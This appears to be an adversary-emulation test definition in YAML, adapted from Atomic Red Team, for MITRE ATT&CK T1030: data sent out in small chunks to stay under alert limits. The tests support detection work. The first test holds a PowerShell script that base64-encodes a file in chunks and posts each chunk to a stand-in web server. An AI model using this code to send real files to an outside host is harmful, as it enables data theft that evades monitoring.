@@ -1,0 +1,112 @@
+attack_technique: T1030
+display_name: Data Transfer Size Limits
+tactics:
+  - exfiltration
+description: Adversaries split stolen data into chunks below size thresholds so each transfer stays under alerting
+  limits.
+defenses:
+  - Detections that sum transfers per destination over time instead of per request.
+  - Data loss prevention on outbound channels.
+tests:
+  - id: 505d56dc-5167-4a72-bab5-494baa243d70
+    name: File posted to a web server in small base64 chunks
+    description: Reads a file in fixed-size chunks and posts each one, base64-encoded, to a web server, keeping every
+      transfer small.
+    source:
+      type: art
+      art_guid: f0287b58-f4bc-40f6-87eb-692e126e7f8f
+      art_name: Network-Based Data Transfer in Small Chunks
+      changes: Sends a 64 KB decoy file the test creates (ART's source file is a placeholder you must replace) in
+        16 KB chunks; success checks the server answered every chunk (any HTTP status); cleanup is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: true
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      destination_url:
+        description: Web server to post to.
+        type: url
+        default: https://example.com
+      chunk_size:
+        description: Chunk size in KB.
+        type: integer
+        default: '16'
+    execute:
+      shell: powershell
+      command: |
+        $f = "$env:TEMP\simtest-T1030-decoy.bin"
+        $b = New-Object byte[] 65536
+        (New-Object Random).NextBytes($b)
+        [IO.File]::WriteAllBytes($f, $b)
+        $file = [System.IO.File]::OpenRead($f)
+        $buffer = New-Object Byte[] (#{chunk_size} * 1KB)
+        $sent = 0; $answered = 0
+        while ($bytesRead = $file.Read($buffer, 0, $buffer.Length)) {
+          $encodedChunk = [Convert]::ToBase64String($buffer, 0, $bytesRead); $sent++
+          try { Invoke-WebRequest -Uri "#{destination_url}" -Method Post -Body $encodedChunk -UseBasicParsing -ErrorAction Stop | Out-Null; $answered++ } catch { if ($_.Exception.Response) { $answered++ } }
+        }
+        $file.Close()
+        Write-Output "$answered of $sent chunks answered"
+        if ($sent -lt 1 -or $answered -ne $sent) { exit 1 }
+        exit 0
+    success_criteria: Every chunk is answered by the server.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "$env:TEMP\simtest-T1030-decoy.bin" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "$env:TEMP\simtest-T1030-decoy.bin")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Files split into equal-size chunks (split -b, custom chunking) shortly before many small uploads of
+        the same size or base64 bodies to one destination.
+      false_positives: Upload clients chunk large files; repeated small POSTs of base64 from scripts are unusual.
+    references:
+      - https://attack.mitre.org/techniques/T1030/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1030/T1030.yaml
+
+  - id: dbcd97aa-7f67-49d6-99a1-8bb6f9db1854
+    name: File split into 5 MB chunks with split
+    description: Creates a 25 MB file of random data and splits it into 5 MB pieces with split -b, ready to send in
+      chunks that stay under size limits.
+    source:
+      type: art
+      art_guid: ab936c51-10f4-46ce-9144-e02137b2016a
+      art_name: Data Transfer Size Limits
+      changes: Works in a private folder instead of /tmp/T1030; success checks five chunks were made; cleanup is verified.
+    platforms:
+      - macos
+      - linux
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: true
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    execute:
+      shell: sh
+      command: |
+        D="${TMPDIR:-/tmp}/simtest-T1030"
+        mkdir -p "$D" && chmod 700 "$D" && cd "$D" || exit 1
+        dd if=/dev/urandom of=T1030_urandom bs=1000000 count=25 2>/dev/null
+        split -b 5000000 T1030_urandom
+        ls -l "$D"
+        [ "$(ls "$D" | grep -c "^xa")" -eq 5 ] || exit 1
+    success_criteria: split produces five 5 MB chunks.
+    cleanup:
+      shell: sh
+      command: rm -rf "${TMPDIR:-/tmp}/simtest-T1030"
+      verify: '[ ! -e "${TMPDIR:-/tmp}/simtest-T1030" ]'
+    analyst_notes:
+      triage: Files split into equal-size chunks (split -b, custom chunking) shortly before many small uploads of
+        the same size or base64 bodies to one destination.
+      false_positives: Upload clients chunk large files; repeated small POSTs of base64 from scripts are unusual.
+    references:
+      - https://attack.mitre.org/techniques/T1030/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1030/T1030.yaml
